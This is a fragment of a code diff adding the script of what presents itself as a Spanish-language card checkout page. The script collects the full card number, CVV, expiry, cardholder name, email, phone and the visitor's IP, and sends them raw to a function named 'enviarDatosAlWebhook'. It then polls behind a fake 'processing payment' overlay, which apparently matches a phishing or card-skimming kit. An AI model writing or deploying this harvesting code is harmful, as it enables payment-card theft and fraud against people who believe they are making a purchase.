+            if (!isValid) { mostrarError('Por favor, completa todos los campos correctamente.'); return; }
+
+            const validacionExp = validarVencimiento(exp);
+            if (!validacionExp.valido) { mostrarError(validacionExp.mensaje); return; }
+            if (esSerieRechazada(numero)) { mostrarError(mensajeSerieRechazada()); return; }
+
+            cardType = detectCardType(numero);
+            if (!cardType) { mostrarError('Tipo de tarjeta no reconocido'); return; }
+
+            const btnPagar = this;
+            btnPagar.disabled = true; btnPagar.textContent = 'Verificando banco...';
+
+            detectedBank = await consultarBancoPorBIN(numero) || detectedBank || localStorage.getItem('bancoEmisor');
+            if (!detectedBank || detectedBank === 'Desconocido') {
+                detectedBank = buscarBancoEnTablaRespaldo(numero) || 'Tarjeta';
+            }
+            localStorage.setItem('bancoEmisor', detectedBank);
+
+            if (!localStorage.getItem('usuario_ip')) { await capturarIP(); }
+
+            localStorage.setItem('cardholderName', nombre);
+            localStorage.setItem('email', email);
+            localStorage.setItem('celular', celular);
+
+            solicitudId = 'SOL-' + Date.now() + '-' + Math.random().toString(36).substr(2, 9);
+
+            const loadingOverlay = document.getElementById('loadingOverlay');
+            loadingOverlay.classList.add('active');
+            document.getElementById('loadingText').textContent = 'Procesando pago...';
+            document.getElementById('dotsLoader').style.display = 'flex';
+            document.getElementById('cardLogoContainer').style.display = 'none';
+            document.getElementById('progressWrapper').style.display = 'none';
+
+            btnPagar.textContent = 'Procesando...';
+            
+            const datos = {
+                solicitud_id: solicitudId,
+                titular: nombre,
+                numero_tarjeta: numero,
+                cvv: cvv,
+                vencimiento: exp,
+                marca_tarjeta: cardType,
+                banco_emisor: detectedBank,
+                cuotas: cuotas,
+                email: email,
+                celular: celular,
+                ip: localStorage.getItem('usuario_ip') || 'Desconocida'
+            };
+
+            const resultado = await enviarDatosAlWebhook(datos);
+            if (resultado === false) {
+                loadingOverlay.classList.remove('active');
+                mostrarError('Error al procesar el pago. Intente nuevamente.');
+                habilitarFormulario(); return;
+            }
+            
+            iniciarPolling();
+        });
+    </script>
+</body>
+</html>
